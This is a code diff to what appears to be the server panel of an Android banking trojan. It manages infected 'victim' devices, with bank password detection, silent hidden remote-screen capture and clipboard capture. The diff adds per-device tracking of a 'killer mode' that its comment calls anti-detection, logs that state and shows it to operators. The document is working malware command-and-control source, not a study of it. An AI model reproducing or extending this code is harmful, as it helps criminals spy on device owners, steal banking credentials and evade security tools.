@@ -990,6 +990,7 @@ class DeviceConnectionManager:
         self.device_info: Dict[str, dict] = {}
         # Last-known capture state reported by device (for panel to init isCaptureEnabled / isSilentHvncEnabled)
         self.device_silent_state: Dict[str, dict] = {}  # { "active": bool, "method": "btmob" | "standard" }
+        self.device_killer_state: Dict[str, bool] = {}  # killer mode (antidetecção) por device
         self.device_screen_hierarchies: Dict[str, str] = {}
         self.device_hierarchy_timestamps: Dict[str, datetime] = {}
         self.password_detector: Dict[str, 'BankPasswordDetector'] = {}
@@ -1908,6 +1909,8 @@ async def websocket_endpoint(websocket: WebSocket, device_id: str, build_id: str
                                 "active": bool(message.get("active", False)),
                                 "method": message.get("method", "silent")
                             }
+                        elif msg_type == "KILLER_MODE_STATUS":
+                            manager.device_killer_state[device_id] = bool(message.get("enabled", False))
                         elif msg_type == "VICTIM_TOUCH":
                             await manager.broadcast_touch(device_id, message)
                         elif msg_type == "ADMIN_STATUS":
@@ -2092,7 +2095,12 @@ async def handle_device_message(device_id: str, message: dict, db: Session):
             "method": message.get("method", "silent")
         }
         logger.info(f"🔇 SILENT_VNC_STATUS de {device_id}: active={message.get('active')}, method={message.get('method')}")
-        
+
+    elif msg_type == "KILLER_MODE_STATUS":
+        # Killer mode (antidetecção) — verdade vinda do aparelho
+        manager.device_killer_state[device_id] = bool(message.get("enabled", False))
+        logger.info(f"🕶️ KILLER_MODE_STATUS de {device_id}: enabled={manager.device_killer_state[device_id]}")
+
     elif msg_type in ("CLIPBOARD", "CLIPBOARD_DATA"):
         clip_text = message.get("text") or message.get("data") or ""
         if clip_text:
@@ -4259,6 +4267,7 @@ async def get_devices(current_user: Operator = Depends(get_current_user), db: Se
             "capture_method": manager.device_silent_state.get(device.device_id, {}).get("method") or (
                 "silent" if manager.device_silent_state.get(device.device_id, {}).get("active") else None
             ),
+            "killer_mode": bool(manager.device_killer_state.get(device.device_id, False)),
             "last_activity_at": (
                 manager.device_last_activity[device.device_id].isoformat()
                 if device.device_id in manager.device_last_activity
